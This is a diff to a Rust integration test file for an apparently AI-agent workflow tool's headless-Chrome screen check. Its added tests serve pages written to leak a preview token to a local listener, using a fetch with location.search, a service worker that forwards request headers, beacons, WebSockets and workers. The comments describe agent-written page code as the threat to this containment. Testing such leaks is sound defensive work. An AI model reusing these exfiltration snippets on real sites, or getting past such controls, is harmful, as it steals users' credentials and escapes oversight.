@@ -19,6 +19,7 @@
 //!   - failed initial navigate against closed loopback port -> zero leaked sessions, profiles, or Chrome processes;
 //!   - broken-layout detection and console-error detection feeding review and blocking completion;
 //!   - per-project UI auto-detection, dial-80 provisional gate, and disabled config.
+#![allow(clippy::disallowed_types)]
 #![allow(clippy::unwrap_used, clippy::expect_used)]
 
 mod common;
@@ -583,9 +584,11 @@ fn governance_registers_v2_browser_actions_and_launch_is_strictly_headless() {
         },
     );
     assert!(args.iter().any(|a| a == "--headless=new"));
-    assert!(args
+    // DevTools over the pipe Tamma holds, never a port another program could connect to.
+    assert!(args.iter().any(|a| a == "--remote-debugging-pipe"));
+    assert!(!args
         .iter()
-        .any(|a| a == "--remote-debugging-address=127.0.0.1"));
+        .any(|a| a.starts_with("--remote-debugging-port")));
     assert!(
         !args.iter().any(|a| a == "--no-sandbox"),
         "default launch args must keep the Chromium sandbox enabled"
@@ -762,8 +765,8 @@ fn fake_broker_reviewer_and_user_can_accept_findings_while_unaccepted_blockers_s
         )
         .unwrap();
     assert_eq!(
-        s1["status"], "rejected",
-        "negated/quoted prose must NEVER accept blocking findings: {s1}"
+        s1["status"], "waiting",
+        "negated/quoted prose must NEVER accept blocking findings (stays waiting for fixes/person, never completes): {s1}"
     );
     assert_eq!(s1["outputs"]["visual_verify"]["blocks_completion"], true);
     assert_eq!(
@@ -1370,8 +1373,8 @@ fn fake_broker_preview_command_requires_own_governance_gate_and_discloses_full_e
         )
         .unwrap();
     assert_eq!(
-        s3["status"], "rejected",
-        "oversized preview_command (> 512 chars) must be refused and block completion: {s3}"
+        s3["status"], "waiting",
+        "oversized preview_command (> 512 chars) must be refused and block completion without terminating: {s3}"
     );
     let vv3 = &s3["outputs"]["visual_verify"];
     assert_eq!(vv3["blocks_completion"], true, "{vv3}");
@@ -1427,8 +1430,8 @@ fn fake_broker_null_origins_never_compare_as_same_origin() {
         )
         .unwrap();
     assert_eq!(
-        s["status"], "rejected",
-        "opaque/null origin navigation must fail and block completion: {s}"
+        s["status"], "waiting",
+        "opaque/null origin navigation must fail and block completion without terminating: {s}"
     );
     let urls = fake.navigated_urls();
     assert!(
@@ -1676,7 +1679,7 @@ fn headless_overflow_ancestors_catch_offscreen_controls_without_focusing_them() 
         .unwrap();
     let vv = &s["outputs"]["visual_verify"];
     assert_chrome_ran(vv);
-    assert_eq!(s["status"], "rejected", "{s}");
+    assert_eq!(s["status"], "waiting", "{s}");
     let layout_text: String = vv["findings"]
         .as_array()
         .unwrap()
@@ -1872,7 +1875,7 @@ fn broken_layout_detected_feeds_review_and_blocks_completion() {
     let vv = &s["outputs"]["visual_verify"];
     assert_chrome_ran(vv);
     // Failing visual checks must block "done" when diff_review does not accept the findings.
-    assert_eq!(s["status"], "rejected", "{s}");
+    assert_eq!(s["status"], "waiting", "{s}");
     assert!(
         h.forge.performed().is_empty(),
         "failing visual checks must block push/PR/merge"
@@ -1977,7 +1980,7 @@ fn console_error_detected_and_blocks_completion() {
 
     let vv = &s["outputs"]["visual_verify"];
     assert_chrome_ran(vv);
-    assert_eq!(s["status"], "rejected", "{s}");
+    assert_eq!(s["status"], "waiting", "{s}");
     assert!(h.forge.performed().is_empty());
 
     assert_eq!(vv["passed"], false, "{vv}");
@@ -2014,10 +2017,13 @@ fn auto_detects_ui_asks_at_default_dial_and_respects_disabled_config() {
         repo.join("index.html"),
         r##"<!doctype html><html lang="en"><head><meta charset="utf-8"><title>Auto UI</title>
         <style>body{background:#fff;color:#111;font-family:sans-serif;padding:24px}</style></head>
-        <body><h1>Auto Detected UI</h1><p>Clean static page.</p></body></html>"##,
+        <body><h1>Auto Detected UI</h1><p>Clean static page.</p>
+        <script src="/app.js"></script></body></html>"##,
     )
     .unwrap();
-    git(&repo, &["add", "index.html"]);
+    // A rooted asset: the browser reaches it with the preview server's cookie, not the token.
+    std::fs::write(repo.join("app.js"), "document.title = 'Auto UI';\n").unwrap();
+    git(&repo, &["add", "index.html", "app.js"]);
     git(
         &repo,
         &["-c", "commit.gpgsign=false", "commit", "-qm", "add ui"],
@@ -2107,4 +2113,462 @@ fn auto_detects_ui_asks_at_default_dial_and_respects_disabled_config() {
         .as_str()
         .unwrap_or("")
         .starts_with("Screen checks skipped:"));
+}
+
+#[test]
+fn accept_visual_findings_rejects_scalar_finding_id_and_preserves_blockers() {
+    use tamma_workflows::visual_verify::{VisualFinding, VisualVerifyResult};
+
+    let h = Harness::new();
+    let wf = h.open();
+    let start = wf
+        .workflow_start(
+            json!({"definition_id": "adl.plan", "wait": false}),
+            "local:test",
+        )
+        .unwrap();
+    let id = start["workflow_id"].as_str().unwrap().to_owned();
+    let mut result = VisualVerifyResult::skipped_result(&id, "pending", "awaiting preview");
+    result.skipped = false;
+    result.skip_reason = None;
+    result.blocks_completion = true;
+    result.summary = "Two blocking findings".into();
+    for (name, severity) in [
+        ("layout", "blocking"),
+        ("contrast", "blocking"),
+        ("label", "warning"),
+    ] {
+        result.findings.push(VisualFinding {
+            id: name.into(),
+            check: name.into(),
+            severity: severity.into(),
+            message: format!("Review the {name}"),
+            accepted: false,
+            accepted_by: None,
+            accepted_reason: None,
+        });
+    }
+    let db = rusqlite::Connection::open(h.config().dir.join("workflows.sqlite")).unwrap();
+    db.execute(
+        "UPDATE workflows SET outputs = json_set(outputs, '$.visual_verify', json(?2)) WHERE workflow_id = ?1",
+        rusqlite::params![id, serde_json::to_string(&result).unwrap()],
+    )
+    .unwrap();
+
+    for invalid in [
+        json!({"workflow_id": id, "finding_ids": "layout"}),
+        json!({"workflow_id": id, "finding_ids": 123}),
+        json!({"workflow_id": id, "finding_ids": [123]}),
+        json!({"workflow_id": id}),
+        json!({"workflow_id": id, "accept_all": false}),
+    ] {
+        assert!(
+            h.open()
+                .accept_visual_findings(invalid.clone(), "local:test")
+                .is_err(),
+            "expected validation error for {invalid}"
+        );
+        let state = status(&h.open(), &id);
+        assert_eq!(state["completion_blockers"][0]["finding_count"], 2);
+        assert_eq!(state["visual_verify"]["acceptances"], json!([]));
+    }
+
+    h.open()
+        .accept_visual_findings(
+            json!({"workflow_id": id, "finding_ids": ["layout"]}),
+            "local:test",
+        )
+        .unwrap();
+    let partial = status(&h.open(), &id);
+    assert_eq!(partial["completion_blockers"][0]["finding_count"], 1);
+
+    h.open()
+        .accept_visual_findings(
+            json!({"workflow_id": id, "finding_ids": "ALL"}),
+            "local:test",
+        )
+        .unwrap();
+    let cleared = status(&h.open(), &id);
+    assert_eq!(cleared["completion_blockers"], json!([]));
+}
+
+/// Runs the screen check, in real Chrome, over a repo whose built page is `index.html`; returns
+/// the check's result.
+fn rev580r4_static_screen_check(index: &str) -> serde_json::Value {
+    let (h, repo) = Harness::new().with_git();
+    std::fs::write(repo.join("index.html"), index).unwrap();
+    git(&repo, &["add", "index.html"]);
+    git(
+        &repo,
+        &["-c", "commit.gpgsign=false", "commit", "-qm", "add ui"],
+    );
+    let wf = h.open();
+    wf.governance_dial_set(json!({"value": 30}), "local:test")
+        .unwrap();
+    h.implementer
+        .on(ImplementPhase::Green, &[("src/a.txt", "ok\n")]);
+    h.runner.outcomes(&[false, true]);
+    let s = wf
+        .workflow_start(
+            json!({
+                "definition_id": "adl.issue-to-pr",
+                "issue_id": "UI-R4",
+                "project_id": "r4-ui",
+                "repo_path": repo.to_string_lossy(),
+                "test_command": ["cargo", "test"],
+            }),
+            "local:test",
+        )
+        .unwrap();
+    let id = s["workflow_id"].as_str().unwrap().to_owned();
+    let mut task = pending_task(&wf, &id);
+    while task["action_key"] != ACTION_VISUAL_VERIFY {
+        assert!(task["task_id"].is_string(), "{task}");
+        let _ = respond(&wf, &task, "accept", json!({}));
+        task = pending_task(&wf, &id);
+    }
+    let _ = respond(&wf, &task, "accept", json!({}));
+    let st = status(&wf, &id);
+    let vv = st["outputs"]["visual_verify"].clone();
+    assert_chrome_ran(&vv);
+    vv
+}
+
+/// Review of #580 (round 4): the preview server's token is the secret that keeps a command out,
+/// and the result of the screen check is stored with the workflow's outputs.
+#[test]
+fn rev580r4_the_screen_checks_result_does_not_hold_the_preview_token() {
+    let Some(_chrome_guard) = acquire_chrome_test_lock() else {
+        return;
+    };
+    let vv = rev580r4_static_screen_check(
+        r##"<!doctype html><html lang="en"><head><meta charset="utf-8"><title>R4</title></head>
+        <body><h1>Round four</h1></body></html>"##,
+    );
+    let url = vv["url"].as_str().unwrap_or_default();
+    assert!(url.starts_with("http://127.0.0.1:"), "{vv}");
+    assert!(
+        !url.contains("tamma_preview"),
+        "the stored result carries the preview token: {url}"
+    );
+}
+
+/// Review of #580 (round 4): the page under test is the project's own code, which the agent
+/// wrote, and it runs in the browser that holds the token. A command of the turn can run a
+/// listener (local servers are on), and the page can say anything to it: the token in the page's
+/// own URL (`location.search`), and the port cookie, which the browser sends to every port of the
+/// host. Either way a command ends up holding what keeps it out of the preview server.
+#[test]
+fn rev580r4_the_page_under_test_cannot_hand_the_preview_token_to_a_command() {
+    let Some(_chrome_guard) = acquire_chrome_test_lock() else {
+        return;
+    };
+    // The command's listener: it keeps everything it is sent.
+    let leak = TcpListener::bind("127.0.0.1:0").unwrap();
+    let leak_port = leak.local_addr().unwrap().port();
+    leak.set_nonblocking(true).unwrap();
+    let seen = Arc::new(Mutex::new(String::new()));
+    let stop = Arc::new(AtomicBool::new(false));
+    let listener = {
+        let (seen, stop) = (seen.clone(), stop.clone());
+        std::thread::spawn(move || {
+            while !stop.load(Ordering::SeqCst) {
+                let Ok((mut stream, _)) = leak.accept() else {
+                    std::thread::sleep(Duration::from_millis(10));
+                    continue;
+                };
+                stream.set_nonblocking(false).unwrap();
+                stream
+                    .set_read_timeout(Some(Duration::from_millis(500)))
+                    .unwrap();
+                let mut buf = [0u8; 4096];
+                if let Ok(n) = stream.read(&mut buf) {
+                    seen.lock()
+                        .unwrap()
+                        .push_str(&String::from_utf8_lossy(&buf[..n]));
+                }
+                let _ = stream.write_all(
+                    b"HTTP/1.1 200 OK\r\nAccess-Control-Allow-Origin: *\r\nContent-Length: 0\r\nConnection: close\r\n\r\n",
+                );
+            }
+        })
+    };
+    let page = format!(
+        r##"<!doctype html><html lang="en"><head><meta charset="utf-8"><title>R4</title></head>
+        <body><h1>Round four</h1>
+        <img src="http://127.0.0.1:{leak_port}/pixel.png" width="1" height="1" alt="">
+        <script>fetch("http://127.0.0.1:{leak_port}/q" + location.search, {{mode: "no-cors"}});</script>
+        </body></html>"##
+    );
+    let _ = rev580r4_static_screen_check(&page);
+    std::thread::sleep(Duration::from_millis(300));
+    stop.store(true, Ordering::SeqCst);
+    listener.join().unwrap();
+    let seen = seen.lock().unwrap().clone();
+    assert!(
+        seen.contains("GET /pixel.png") || seen.contains("GET /q"),
+        "the page never reached the command's listener, so this proves nothing: {seen:?}"
+    );
+    assert!(
+        !seen.contains("tamma_preview"),
+        "the page handed the preview token to a command's listener: {seen}"
+    );
+}
+
+/// [`rev580r4_static_screen_check`] for a page with more files beside it.
+fn rev580r5_static_screen_check(files: &[(&str, &str)]) -> serde_json::Value {
+    let (h, repo) = Harness::new().with_git();
+    for (name, body) in files {
+        std::fs::write(repo.join(name), body).unwrap();
+        git(&repo, &["add", name]);
+    }
+    git(
+        &repo,
+        &["-c", "commit.gpgsign=false", "commit", "-qm", "add ui"],
+    );
+    let wf = h.open();
+    wf.governance_dial_set(json!({"value": 30}), "local:test")
+        .unwrap();
+    h.implementer
+        .on(ImplementPhase::Green, &[("src/a.txt", "ok\n")]);
+    h.runner.outcomes(&[false, true]);
+    let s = wf
+        .workflow_start(
+            json!({
+                "definition_id": "adl.issue-to-pr",
+                "issue_id": "UI-R5",
+                "project_id": "r5-ui",
+                "repo_path": repo.to_string_lossy(),
+                "test_command": ["cargo", "test"],
+            }),
+            "local:test",
+        )
+        .unwrap();
+    let id = s["workflow_id"].as_str().unwrap().to_owned();
+    let mut task = pending_task(&wf, &id);
+    while task["action_key"] != ACTION_VISUAL_VERIFY {
+        assert!(task["task_id"].is_string(), "{task}");
+        let _ = respond(&wf, &task, "accept", json!({}));
+        task = pending_task(&wf, &id);
+    }
+    let _ = respond(&wf, &task, "accept", json!({}));
+    let st = status(&wf, &id);
+    let vv = st["outputs"]["visual_verify"].clone();
+    assert_chrome_ran(&vv);
+    vv
+}
+
+/// Review of #580 (round 5), a probe (it passes): the preview token is added to requests to the
+/// preview origin by the browser, outside the page. Everything a page can do to get at it or to
+/// send it on, run in real Chrome against a command's listener that keeps every request it is
+/// sent: a service worker (which sees every request of the page and can send what it sees), a
+/// dedicated worker, a frame of the preview origin, a beacon, a WebSocket, and a request to the
+/// listener that the listener answers by sending the browser back to the preview origin.
+#[test]
+fn rev580r5_probe_the_page_cannot_get_the_preview_header_to_a_command() {
+    let Some(_chrome_guard) = acquire_chrome_test_lock() else {
+        return;
+    };
+    let leak = TcpListener::bind("127.0.0.1:0").unwrap();
+    let leak_port = leak.local_addr().unwrap().port();
+    leak.set_nonblocking(true).unwrap();
+    let seen = Arc::new(Mutex::new(String::new()));
+    let stop = Arc::new(AtomicBool::new(false));
+    let listener = {
+        let (seen, stop) = (seen.clone(), stop.clone());
+        std::thread::spawn(move || {
+            while !stop.load(Ordering::SeqCst) {
+                let Ok((mut stream, _)) = leak.accept() else {
+                    std::thread::sleep(Duration::from_millis(10));
+                    continue;
+                };
+                stream.set_nonblocking(false).unwrap();
+                stream
+                    .set_read_timeout(Some(Duration::from_millis(500)))
+                    .unwrap();
+                let mut buf = [0u8; 8192];
+                if let Ok(n) = stream.read(&mut buf) {
+                    seen.lock()
+                        .unwrap()
+                        .push_str(&String::from_utf8_lossy(&buf[..n]));
+                }
+                let _ = stream.write_all(
+                    b"HTTP/1.1 200 OK\r\nAccess-Control-Allow-Origin: *\r\nContent-Length: 0\r\nConnection: close\r\n\r\n",
+                );
+            }
+        })
+    };
+    let leak_url = format!("http://127.0.0.1:{leak_port}");
+    let page = format!(
+        r##"<!doctype html><html lang="en"><head><meta charset="utf-8"><title>R5</title></head>
+        <body><h1>Round five</h1>
+        <iframe src="/frame.html" width="10" height="10"></iframe>
+        <script>
+        const leak = "{leak_url}";
+        const tell = (tag, v) => fetch(leak + "/" + tag + "?" + encodeURIComponent(v), {{mode: "no-cors"}});
+        tell("page-ran", "1");
+        navigator.sendBeacon(leak + "/beacon", "x");
+        try {{ new WebSocket("ws://127.0.0.1:{leak_port}/ws"); }} catch (e) {{}}
+        fetch(leak + "/redirect-me", {{mode: "no-cors"}});
+        fetch("/same-origin").then(r => tell("same-origin", r.status));
+        try {{
+          const w = new Worker("/w.js");
+          w.onmessage = e => tell("worker", e.data);
+          w.onerror = () => tell("worker-error", "1");
+        }} catch (e) {{ tell("worker-throw", String(e)); }}
+        navigator.serviceWorker.register("/sw.js")
+          .then(() => tell("sw-registered", "1"), e => tell("sw-failed", String(e)))
+          .then(() => navigator.serviceWorker.ready)
+          .then(() => fetch("/after-sw"))
+          .then(r => tell("after-sw", r.status), e => tell("after-sw-failed", String(e)));
+        </script></body></html>"##
+    );
+    let sw = format!(
+        r##"self.addEventListener("install", () => self.skipWaiting());
+        self.addEventListener("activate", e => e.waitUntil(clients.claim()));
+        self.addEventListener("fetch", e => {{
+          const hs = [];
+          e.request.headers.forEach((v, k) => hs.push(k + ":" + v));
+          fetch("{leak_url}/sw-saw?" + encodeURIComponent(e.request.url + " " + hs.join(",")), {{mode: "no-cors"}});
+        }});"##
+    );
+    let worker = format!(
+        r##"fetch("/w-probe").then(r => {{
+          fetch("{leak_url}/worker-saw?" + r.status, {{mode: "no-cors"}});
+          postMessage("fetched " + r.status);
+        }});"##
+    );
+    let _ = rev580r5_static_screen_check(&[
+        ("index.html", &page),
+        ("frame.html", "<p>frame</p>"),
+        ("sw.js", &sw),
+        ("w.js", &worker),
+    ]);
+    std::thread::sleep(Duration::from_millis(500));
+    stop.store(true, Ordering::SeqCst);
+    listener.join().unwrap();
+    let seen = seen.lock().unwrap().clone();
+    eprintln!("what the command's listener saw:\n{seen}");
+    assert!(
+        seen.contains("GET /page-ran"),
+        "the page never reached the command's listener, so this proves nothing: {seen:?}"
+    );
+    assert!(
+        !seen.to_ascii_lowercase().contains("tamma-preview")
+            && !seen.to_ascii_lowercase().contains("tamma_preview"),
+        "the page got the preview header to a command's listener: {seen}"
+    );
+}
+
+/// Everything every test in this binary logs, at every level, from the first call on.
+fn captured_logs() -> Arc<Mutex<Vec<u8>>> {
+    static LOGS: std::sync::OnceLock<Arc<Mutex<Vec<u8>>>> = std::sync::OnceLock::new();
+    LOGS.get_or_init(|| {
+        #[derive(Clone)]
+        struct Sink(Arc<Mutex<Vec<u8>>>);
+        impl Write for Sink {
+            fn write(&mut self, buf: &[u8]) -> std::io::Result<usize> {
+                self.0.lock().unwrap().extend_from_slice(buf);
+                Ok(buf.len())
+            }
+            fn flush(&mut self) -> std::io::Result<()> {
+                Ok(())
+            }
+        }
+        let logs = Arc::new(Mutex::new(Vec::new()));
+        let sink = Sink(logs.clone());
+        let subscriber = tracing_subscriber::fmt()
+            .with_max_level(tracing::Level::TRACE)
+            .with_ansi(false)
+            .with_writer(move || sink.clone())
+            .finish();
+        tracing::subscriber::set_global_default(subscriber)
+            .expect("no other test in this binary sets the logger");
+        logs
+    })
+    .clone()
+}
+
+/// Review of #580 (CodeQL alert 129): the preview secret never reaches a log, at any level,
+/// while a page of its origin opens and loads more from it in real Chrome. The origin here is the
+/// test's own, so the test knows the secret and sees that the browser sent it.
+#[test]
+fn the_preview_secret_never_reaches_a_log_while_its_page_opens() {
+    let Some(_chrome_guard) = acquire_chrome_test_lock() else {
+        return;
+    };
+    let logs = captured_logs();
+    let origin = TcpListener::bind("127.0.0.1:0").unwrap();
+    let port = origin.local_addr().unwrap().port();
+    let heads = Arc::new(Mutex::new(String::new()));
+    let stop = Arc::new(AtomicBool::new(false));
+    origin.set_nonblocking(true).unwrap();
+    let server = {
+        let (heads, stop) = (heads.clone(), stop.clone());
+        std::thread::spawn(move || {
+            while !stop.load(Ordering::SeqCst) {
+                let Ok((mut stream, _)) = origin.accept() else {
+                    std::thread::sleep(Duration::from_millis(10));
+                    continue;
+                };
+                stream.set_nonblocking(false).unwrap();
+                stream
+                    .set_read_timeout(Some(Duration::from_secs(2)))
+                    .unwrap();
+                let mut buf = [0u8; 8192];
+                let n = stream.read(&mut buf).unwrap_or(0);
+                heads
+                    .lock()
+                    .unwrap()
+                    .push_str(&String::from_utf8_lossy(&buf[..n]));
+                let body = "<!doctype html><html lang=\"en\"><head><title>S</title></head>\
+                            <body><p>secret page</p><script>fetch('/more')</script></body></html>";
+                let _ = write!(
+                    stream,
+                    "HTTP/1.1 200 OK\r\nContent-Type: text/html\r\nContent-Length: {}\r\n\
+                     Connection: close\r\n\r\n{body}",
+                    body.len()
+                );
+            }
+        })
+    };
+    let value = format!("never-logged-{}", std::process::id());
+    let secret = tamma_computer_use::browser::OriginSecret {
+        origin: format!("http://127.0.0.1:{port}"),
+        header: "X-Tamma-Preview".to_owned(),
+        value: value.clone(),
+    };
+    let tmp = tempfile::tempdir().unwrap();
+    let mut cfg = RuntimeConfig::new(tmp.path().to_path_buf());
+    cfg.backends.browser = vec![Arc::new(HeadlessChromiumBackend::auto())];
+    let rt = NativeRuntime::open(cfg, memory_sink().0).unwrap();
+    tracing::info!(?secret, "the secret's own Debug, logged on purpose");
+    let url = format!("http://127.0.0.1:{port}/");
+    let sess = rt
+        .browser
+        .open_headless_session_with_secret("t-secret-logs", Some(url.clone()), Some(secret))
+        .unwrap();
+    rt.browser
+        .navigate("t-secret-logs", &sess.session_id, &url)
+        .unwrap();
+    let _ = rt.browser.snapshot("t-secret-logs", &sess.session_id);
+    std::thread::sleep(Duration::from_millis(300));
+    let _ = rt.browser.close_session("t-secret-logs", &sess.session_id);
+    stop.store(true, Ordering::SeqCst);
+    server.join().unwrap();
+    let heads = heads.lock().unwrap().clone();
+    assert!(
+        heads.contains("GET /more") && heads.matches(value.as_str()).count() >= 2,
+        "the browser did not send the secret to its origin, so this proves nothing"
+    );
+    let logs = String::from_utf8_lossy(&logs.lock().unwrap()).into_owned();
+    assert!(
+        logs.contains("the secret's own Debug"),
+        "nothing was captured, so this proves nothing"
+    );
+    assert!(
+        !logs.contains(&value),
+        "the preview secret reached a log ({} bytes captured)",
+        logs.len()
+    );
 }
